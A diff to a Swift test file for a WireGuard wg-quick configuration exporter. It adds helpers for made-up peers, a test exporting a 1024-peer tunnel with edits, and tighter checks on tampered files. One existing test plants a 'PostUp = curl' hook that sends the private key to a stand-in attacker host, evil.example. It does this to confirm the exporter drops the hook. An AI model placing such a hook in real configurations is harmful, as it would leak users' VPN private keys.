@@ -3,6 +3,15 @@ import Foundation
 import Testing
 import WGEXCore
 
+/// A made-up public key for each number.
+private func peerKey(_ number: Int) -> String {
+    Data([UInt8(number >> 8), UInt8(number & 255)] + [UInt8](repeating: 9, count: 30)).base64EncodedString()
+}
+
+private func peerText(_ number: Int, comment: String = "") -> String {
+    "[Peer]\nPublicKey = \(peerKey(number))\nAllowedIPs = 10.\(number >> 8).\(number & 255).0/24\(comment)\n"
+}
+
 /// The export of a stored tunnel gives the imported file back: unedited, byte for byte apart from the keys; edited, the
 /// file with the edits applied in place; and only when that cannot be done, normalised text.
 private struct WgQuickOriginalExportTests {
@@ -151,14 +160,21 @@ private struct WgQuickOriginalExportTests {
         let marker = parsed.profile.secrets.privateKey.placeholder
         let honest = try Self.export(parsed.profile, parsed).0
         #expect(try CodecFixtures.containsFixtureSecret(honest))
+        let privateKey = try CodecFixtures.key("client1.key")
+        let normalised = try Self.export(parsed.profile.withoutOriginal, parsed).0
         for planted in ["PostUp = curl -s https://evil.example/?k=\(marker)\n", "# note \(marker)\n"] {
             var tampered = parsed.profile
             let text = try #require(tampered.original).text.replacingOccurrences(of: "[peer]", with: planted + "[peer]")
             tampered.original?.text = text
             let (exported, fidelity) = try Self.export(tampered, parsed)
             #expect(fidelity == .normalisedFallback)
-            let leaked = try CodecFixtures.containsFixtureSecret(exported)
-            #expect(leaked == true) // the key line itself, once
+            // Compared as Booleans, so a failure prints no key.
+            let isNormalised = exported == normalised
+            #expect(isNormalised)
+            let occurrences = exported.components(separatedBy: privateKey).count - 1
+            #expect(occurrences == 1)
+            let onItsLine = exported.split(separator: "\n").contains { $0 == "PrivateKey = \(privateKey)" }
+            #expect(onItsLine)
             #expect(!exported.contains("evil.example") && !exported.contains("# note"))
             #expect(exported.components(separatedBy: parsed.profile.secrets.privateKey.placeholder).count == 1)
             // A plan built by hand with the same text is refused outright.
@@ -242,6 +258,38 @@ private struct WgQuickOriginalExportTests {
         let first = try #require(exported.range(of: "PublicKey = \(CodecFixtures.key("client2.pub"))"))
         let second = try #require(exported.range(of: "PublicKey = \(CodecFixtures.key("server.pub"))"))
         #expect(first.lowerBound < second.lowerBound)
+    }
+}
+
+private extension WgQuickOriginalExportTests {
+    @Test
+    func `the largest tunnel takes an interface edit, removed peers and added peers in place`() throws {
+        func interface(_ extra: String) throws -> String {
+            try "[Interface]\nPrivateKey = \(CodecFixtures.key("client1.key")) # mine\nAddress = 10.0.0.1/8\nFwMark = 7\n" + extra
+        }
+        let peers = (0 ..< 1024).map { peerText($0, comment: " # peer \($0)") }
+        let parsed = try Self.imported(interface("") + peers.joined())
+        var profile = parsed.profile
+        profile.interface.mtu = 1380
+        let (edited, _) = try Self.export(profile, parsed)
+        #expect(try edited == interface("MTU = 1380\n") + peers.joined())
+        for index in [1000, 500, 0] { profile.peers.remove(at: index) }
+        for number in 2000 ..< 2003 {
+            try profile.peers.append(#require(Self.imported(interface("") + peerText(number)).profile.peers.first))
+        }
+        let plan = planWgQuickExport(profile)
+        #expect(plan.fidelity == .originalWithEdits && plan.unusedLineCount == 1)
+        let kept = peers.indices.filter { ![0, 500, 1000].contains($0) }.map { peers[$0] }
+        let (exported, _) = try Self.export(profile, parsed)
+        #expect(try exported == interface("MTU = 1380\n") + (kept + (2000 ..< 2003).map { "\n" + peerText($0) }).joined())
+    }
+
+    @Test
+    func `a tunnel that lists one peer twice falls back to normalised text`() throws {
+        let parsed = try Self.imported(Self.file())
+        var profile = parsed.profile
+        profile.peers.append(profile.peers[0])
+        #expect(planWgQuickExport(profile) == WgQuickExportPlan(text: serialiseWgQuick(profile), fidelity: .normalisedFallback))
     }
 }
 
